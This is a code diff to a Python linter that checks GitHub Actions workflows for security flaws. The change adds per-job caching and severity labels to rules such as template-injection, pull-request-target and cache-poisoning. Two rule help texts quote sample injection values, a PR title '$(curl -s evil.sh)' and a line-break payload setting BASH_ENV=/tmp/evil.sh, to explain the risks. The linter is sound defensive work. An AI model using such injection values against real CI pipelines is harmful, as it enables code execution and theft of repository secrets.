@@ -11,9 +11,10 @@ import posixpath
 import re
 from collections.abc import Callable, Iterator
 from dataclasses import dataclass, replace
-from functools import lru_cache
+from functools import lru_cache, wraps
 from itertools import groupby, product
 from pathlib import Path
+from typing import TypeVar
 
 from yaml.nodes import MappingNode, Node, ScalarNode, SequenceNode
 
@@ -52,6 +53,8 @@ from .shell import always_fails, api_fails, script_outputs
 from .taint import INPUT, OUTSIDER, TOJSON, Taint, Tracker
 from .workflow import Step, Workflow, get, items, key_node, scalar
 
+_T = TypeVar("_T")
+
 
 @dataclass(frozen=True)
 class Rule:
@@ -59,8 +62,28 @@ class Rule:
     name: str
     summary: str
     check: Callable[[Workflow], Iterator[Finding]]
-    help: str = ""
-    """Why it matters and how to fix it; shown in code scanning (SARIF ``help``)."""
+    severity: str
+    """In words, since some rules have more than one; for ``--explain`` and the README's table."""
+    help: str
+    """Why it matters and how to fix it; shown by ``--explain`` and in code scanning (SARIF ``help``)."""
+
+
+def _per_job(function: Callable[..., _T]) -> Callable[..., _T]:
+    """Work out ``function(wf, job_id, ...)`` once per check. The rules ask about every job a job
+    needs, and those ask about theirs: with a few dozen jobs that need each other in layers,
+    the same questions would be asked millions of times.
+
+    ``seen`` (the jobs on the way, which cut a circle) isn't part of the question: it changes the
+    answer only in a circle of ``needs:``, which GitHub refuses to run."""
+
+    @wraps(function)
+    def once(wf: Workflow, job_id: str, *args: object) -> _T:
+        key = (function.__name__, job_id, *(a for a in args if not isinstance(a, frozenset)))
+        if key not in wf.answers:
+            wf.answers[key] = function(wf, job_id, *args)
+        return wf.answers[key]  # type: ignore[return-value]
+
+    return once
 
 
 def _at(
@@ -369,6 +392,7 @@ def _keeps_forks_out(node: Node | None, profile: str) -> bool:
         return False
 
 
+@_per_job
 def _job_keeps_forks_out(wf: Workflow, job_id: str, profile: str, seen: frozenset[str] = frozenset()) -> bool:
     """The job never runs for a fork: its ``if:`` keeps forks out, or a job it needs does (and
     this job's ``if:`` doesn't run it anyway with ``always()`` and the like)."""
@@ -934,13 +958,13 @@ _MAX_FILES = 32
 def _repo_file(repo: str, path: str) -> str | None:
     """The text of a file of the repository (``path`` relative to its root), or None if it isn't
     there, is out of the repository (also through a link), is too big or isn't UTF-8."""
-    root = Path(repo).resolve()
-    target = (root / path).resolve()
     try:
+        root = Path(repo).resolve()
+        target = (root / path).resolve()
         if not target.is_relative_to(root) or not target.is_file() or target.stat().st_size > _MAX_FILE:
             return None
         return target.read_text(encoding="utf-8")
-    except (OSError, UnicodeDecodeError):
+    except (OSError, ValueError):  # ValueError: not UTF-8, or a name no file can have
         return None
 
 
@@ -1014,6 +1038,7 @@ class _Stop:
     otherwise it covers only the steps whose ``if:`` has its condition too."""
 
 
+@_per_job
 def _stops(wf: Workflow, job_id: str) -> list[_Stop]:
     """The job's steps that fail unless the commenter may write: one that asks and fails on a no,
     one that fails on the answer of a step before it that only reports (its ``if:`` is about
@@ -1193,6 +1218,7 @@ def _answers(wf: Workflow, job_id: str) -> list[Step]:
     return [step for step in _job_steps(wf, job_id) if _is_answer(step)]
 
 
+@lru_cache(maxsize=4096)
 def _is_answer(step: Step) -> bool:
     check = _permission_check(step)
     return check == _REPORTS or (check is None and _script_answers(step) is not None)
@@ -1494,6 +1520,7 @@ def _failure_after(wf: Workflow, job: Node | None, results: dict[str, str]) -> o
     return UNKNOWN
 
 
+@_per_job
 def _needed_results(wf: Workflow, job_id: str, seen: frozenset[str] = frozenset()) -> dict[str, str]:
     """How the jobs ``job_id`` needs end for a commenter who can't write, for the ones that
     don't succeed for them (see ``_stranger_result``). A needed job with a stop that may be
@@ -1566,6 +1593,7 @@ def _needs(job: Node | None) -> list[str]:
     return []
 
 
+@_per_job
 def _job_checks_commenter(wf: Workflow, job_id: str, seen: frozenset[str] = frozenset()) -> bool:
     """The job's ``if:`` checks who commented, or reads the answer of a permission step in a
     job it ``needs:`` so that it's false for a no, or a job it needs (directly or further up)
@@ -1938,6 +1966,7 @@ RULES: tuple[Rule, ...] = (
         "unpinned-action",
         "Actions and reusable workflows not pinned to a commit SHA",
         unpinned_actions,
+        severity="low for actions/* and github/*, high for other owners, medium for Docker tags",
         help=(
             "A tag or branch such as @v4 can be moved to different code after you've reviewed it; a "
             "full 40-character commit SHA can't. Pin with uses: owner/repo@<sha>  # v4 (workflow-"
@@ -1949,6 +1978,7 @@ RULES: tuple[Rule, ...] = (
         "missing-permissions",
         "No explicit GITHUB_TOKEN permissions",
         missing_permissions,
+        severity="medium",
         help=(
             "Without permissions: the GITHUB_TOKEN gets the repository's default, which may be "
             "read/write for everything. Add permissions: contents: read at the top and widen it per "
@@ -1960,6 +1990,7 @@ RULES: tuple[Rule, ...] = (
         "write-all",
         "'permissions: write-all'",
         write_all,
+        severity="high",
         help=(
             "write-all gives every step a token that can push code, create releases and change "
             "issues. List only the scopes the job needs."
@@ -1971,6 +2002,7 @@ RULES: tuple[Rule, ...] = (
         "Untrusted ${{ }} values (or inputs from unknown callers) inside run:, github-script or"
         " an action's script input",
         template_injection,
+        severity="high; medium for inputs from unknown callers",
         help=(
             "${{ }} values are pasted into the script before it runs, so a pull request title like "
             '$(curl -s evil.sh) runs as code. Pass the value through env: and use "$VAR" in the '
@@ -1985,6 +2017,7 @@ RULES: tuple[Rule, ...] = (
         "pull-request-target",
         "pull_request_target, especially with a checkout of the PR",
         pull_request_target,
+        severity="low; high with a checkout of the pull request",
         help=(
             "pull_request_target runs with secrets and a write token even for pull requests from "
             "forks. Never check out and run the pull request's code in it; use pull_request instead "
@@ -1996,6 +2029,7 @@ RULES: tuple[Rule, ...] = (
         "persisted-credentials",
         "actions/checkout without persist-credentials: false",
         persisted_credentials,
+        severity="low",
         help=(
             "actions/checkout stores the token in .git/config, where every later step (and anything "
             "it downloads) can read it. Set persist-credentials: false unless a step pushes."
@@ -2006,6 +2040,7 @@ RULES: tuple[Rule, ...] = (
         "untrusted-github-env",
         "Untrusted text written to $GITHUB_ENV or $GITHUB_PATH",
         untrusted_github_env,
+        severity="high; medium for inputs from unknown callers",
         help=(
             "Every later step of the job reads $GITHUB_ENV and $GITHUB_PATH. A pull request title "
             "with a line break such as 'x\\nBASH_ENV=/tmp/evil.sh' then sets a variable that makes "
@@ -2018,6 +2053,7 @@ RULES: tuple[Rule, ...] = (
         "secrets-exposure",
         "Secrets pasted into scripts, toJSON(secrets), or 'secrets: inherit' to another repository",
         secrets_exposure,
+        severity="medium; high for toJSON(secrets)",
         help=(
             "${{ secrets.X }} inside run: becomes part of the script text, where quotes break it and "
             'logs or process listings can show it; pass it through env: and use "$X". '
@@ -2030,6 +2066,10 @@ RULES: tuple[Rule, ...] = (
         "workflow-run",
         "workflow_run that checks out or downloads artifacts of the triggering run",
         workflow_run,
+        severity=(
+            "high for a checkout of the triggering commit or artifacts in the workspace; medium"
+            " for other artifact downloads"
+        ),
         help=(
             "A workflow_run workflow runs with secrets and a write token, but the run that triggered "
             "it may have built a fork's pull request: its commit and its artifacts are the fork "
@@ -2042,6 +2082,7 @@ RULES: tuple[Rule, ...] = (
         "comment-command",
         "issue_comment jobs that check out the PR or use secrets without checking the commenter",
         comment_commands,
+        severity="high for a checkout of the pull request; medium for a job with secrets",
         help=(
             "issue_comment runs with secrets and a write token, and anyone who can comment on an "
             "issue or pull request (on a public repository: anyone) starts it. A '/deploy' or '/test' "
@@ -2055,6 +2096,7 @@ RULES: tuple[Rule, ...] = (
         "cache-poisoning",
         "Release jobs that restore a cache, or outsiders' runs allowed to write one",
         cache_poisoning,
+        severity="low; for an opened cache medium, high with a checkout of the outsider's code",
         help=(
             "Every workflow run on the default branch shares one cache. Whatever a run was tricked "
             "into saving there (by a compromised dependency, say) is restored by later runs, and a "
@@ -2071,6 +2113,7 @@ RULE_IDS = frozenset(r.id for r in RULES)
 def check(wf: Workflow, ignore: frozenset[str] = frozenset()) -> list[Finding]:
     """All findings for one workflow, minus ignored rules and inline ``ignore[...]`` comments."""
     found: list[Finding] = []
+    wf.answers.clear()
     for rule in RULES:
         if rule.id in ignore:
             continue
